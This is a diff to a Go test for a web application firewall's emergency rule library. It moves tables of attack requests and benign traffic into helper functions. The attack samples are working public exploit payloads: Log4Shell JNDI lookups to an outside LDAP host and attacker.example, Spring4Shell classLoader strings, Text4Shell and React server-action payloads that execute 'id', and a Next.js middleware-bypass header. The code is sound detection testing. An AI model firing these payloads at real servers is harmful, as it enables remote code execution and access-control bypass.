@@ -68,25 +68,7 @@ func TestEmergencyLibrary(t *testing.T) {
 	if err != nil {
 		t.Fatal(err)
 	}
-	q := url.QueryEscape
-	rscBody := `{"then":"$1:__proto__:then","status":"resolved_model","reason":-1,"value":"{\"then\":\"$B1337\"}",` +
-		`"_response":{"_prefix":"process.mainModule.require('child_process').execSync('id');","_formData":{"get":"$1:constructor:constructor"}}}`
-	attacks := map[string]struct {
-		s    gateway.WAFSample
-		want string
-	}{
-		"log4shell user agent":    {emergencySample(map[string]string{"User-Agent": "${jndi:ldap://203.0.113.9:1389/a}"}, "/", ""), "GM-0001"},
-		"log4shell nested lookup": {emergencySample(nil, "/search?q="+q("${${lower:j}ndi:ldap://x/a}"), ""), "GM-0001"},
-		"log4shell json body":     {jsonSample("/api/login", `{"username":"${jndi:rmi://x/a}"}`), "GM-0001"},
-		"log4shell cookie":        {emergencySample(map[string]string{"Cookie": "session=${jndi:dns://x}"}, "/", ""), "GM-0001"},
-		"spring4shell":            {emergencySample(nil, "/greeting", "class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di&x=1"), "GM-0002"},
-		"spring4shell query":      {emergencySample(nil, "/greeting?class.module.classLoader.URLs%5B0%5D=0", ""), "GM-0002"},
-		"text4shell":              {emergencySample(nil, "/render?tpl="+q("${script:javascript:java.lang.Runtime.getRuntime().exec('id')}"), ""), "GM-0003"},
-		"text4shell header":       {emergencySample(map[string]string{"X-Template": "${dns:address|attacker.example}"}, "/", ""), "GM-0003"},
-		"next middleware bypass":  {emergencySample(map[string]string{"X-Middleware-Subrequest": "middleware:middleware:middleware:middleware:middleware"}, "/admin", ""), "GM-0004"},
-		"react2shell multipart": {multipartSample(map[string]string{"Next-Action": "x"}, "/", "----WebKitFormBoundaryx8jO2oVc6SWP3Sad",
-			[][2]string{{"0", rscBody}, {"1", `"$@0"`}}), "GM-0005"},
-	}
+	attacks := emergencyLibraryAttacks()
 	for name, tc := range attacks {
 		got, err := e.Check(tc.s, nil)
 		if err != nil {
@@ -101,21 +83,7 @@ func TestEmergencyLibrary(t *testing.T) {
 		}
 	}
 
-	browser := map[string]string{
-		"User-Agent": "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/129.0.0.0 Safari/537.36",
-		"Accept":     "text/html,application/xhtml+xml",
-		"Cookie":     "_ga=GA1.1.1234567890.1697040000; session=eyJ1aWQiOjQyfQ.c2lnbmF0dXJl; theme=dark",
-	}
-	benign := map[string]gateway.WAFSample{
-		"page":                emergencySample(browser, "/", ""),
-		"template braces":     emergencySample(browser, "/docs?q="+q("${name} and ${greeting}"), ""),
-		"shell variable text": emergencySample(nil, "/snippets?code="+q("echo ${HOME} ${PATH}"), ""),
-		"class parameter":     emergencySample(nil, "/signup", "class=premium&module=billing&name=Ada"),
-		"form with dollars":   emergencySample(nil, "/checkout", "note="+q("costs $5: constructor kit")),
-		"react action":        multipartSample(map[string]string{"Next-Action": "7f3a"}, "/", "----b", [][2]string{{"1_name", "Ada"}, {"0", `["$K1"]`}}),
-		"json money":          jsonSample("/api/orders", `{"items":[{"sku":"A-100","price":"$12:99"}],"note":"$1 off: constructor sets"}`),
-		"url in query":        emergencySample(nil, "/go?next="+q("https://example.com/a?b=c#d"), ""),
-	}
+	benign := emergencyLibraryBenign()
 	for name, s := range benign {
 		got, err := e.Check(s, nil)
 		if err != nil {
@@ -124,5 +92,51 @@ func TestEmergencyLibrary(t *testing.T) {
 		if len(got) > 0 {
 			t.Errorf("%s: benign request matched %s", name, got[0].Rule.ID)
 		}
+	}
+}
+
+type emergencyAttack struct {
+	s    gateway.WAFSample
+	want string
+}
+
+// emergencyLibraryAttacks are public exploits for the library's CVEs, by the
+// rule each must match.
+func emergencyLibraryAttacks() map[string]emergencyAttack {
+	q := url.QueryEscape
+	rscBody := `{"then":"$1:__proto__:then","status":"resolved_model","reason":-1,"value":"{\"then\":\"$B1337\"}",` +
+		`"_response":{"_prefix":"process.mainModule.require('child_process').execSync('id');","_formData":{"get":"$1:constructor:constructor"}}}`
+	return map[string]emergencyAttack{
+		"log4shell user agent":    {emergencySample(map[string]string{"User-Agent": "${jndi:ldap://203.0.113.9:1389/a}"}, "/", ""), "GM-0001"},
+		"log4shell nested lookup": {emergencySample(nil, "/search?q="+q("${${lower:j}ndi:ldap://x/a}"), ""), "GM-0001"},
+		"log4shell json body":     {jsonSample("/api/login", `{"username":"${jndi:rmi://x/a}"}`), "GM-0001"},
+		"log4shell cookie":        {emergencySample(map[string]string{"Cookie": "session=${jndi:dns://x}"}, "/", ""), "GM-0001"},
+		"spring4shell":            {emergencySample(nil, "/greeting", "class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di&x=1"), "GM-0002"},
+		"spring4shell query":      {emergencySample(nil, "/greeting?class.module.classLoader.URLs%5B0%5D=0", ""), "GM-0002"},
+		"text4shell":              {emergencySample(nil, "/render?tpl="+q("${script:javascript:java.lang.Runtime.getRuntime().exec('id')}"), ""), "GM-0003"},
+		"text4shell header":       {emergencySample(map[string]string{"X-Template": "${dns:address|attacker.example}"}, "/", ""), "GM-0003"},
+		"next middleware bypass":  {emergencySample(map[string]string{"X-Middleware-Subrequest": "middleware:middleware:middleware:middleware:middleware"}, "/admin", ""), "GM-0004"},
+		"react2shell multipart": {multipartSample(map[string]string{"Next-Action": "x"}, "/", "----WebKitFormBoundaryx8jO2oVc6SWP3Sad",
+			[][2]string{{"0", rscBody}, {"1", `"$@0"`}}), "GM-0005"},
+	}
+}
+
+// emergencyLibraryBenign is ordinary traffic no library rule may match.
+func emergencyLibraryBenign() map[string]gateway.WAFSample {
+	q := url.QueryEscape
+	browser := map[string]string{
+		"User-Agent": "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/129.0.0.0 Safari/537.36",
+		"Accept":     "text/html,application/xhtml+xml",
+		"Cookie":     "_ga=GA1.1.1234567890.1697040000; session=eyJ1aWQiOjQyfQ.c2lnbmF0dXJl; theme=dark",
+	}
+	return map[string]gateway.WAFSample{
+		"page":                emergencySample(browser, "/", ""),
+		"template braces":     emergencySample(browser, "/docs?q="+q("${name} and ${greeting}"), ""),
+		"shell variable text": emergencySample(nil, "/snippets?code="+q("echo ${HOME} ${PATH}"), ""),
+		"class parameter":     emergencySample(nil, "/signup", "class=premium&module=billing&name=Ada"),
+		"form with dollars":   emergencySample(nil, "/checkout", "note="+q("costs $5: constructor kit")),
+		"react action":        multipartSample(map[string]string{"Next-Action": "7f3a"}, "/", "----b", [][2]string{{"1_name", "Ada"}, {"0", `["$K1"]`}}),
+		"json money":          jsonSample("/api/orders", `{"items":[{"sku":"A-100","price":"$12:99"}],"note":"$1 off: constructor sets"}`),
+		"url in query":        emergencySample(nil, "/go?next="+q("https://example.com/a?b=c#d"), ""),
 	}
 }
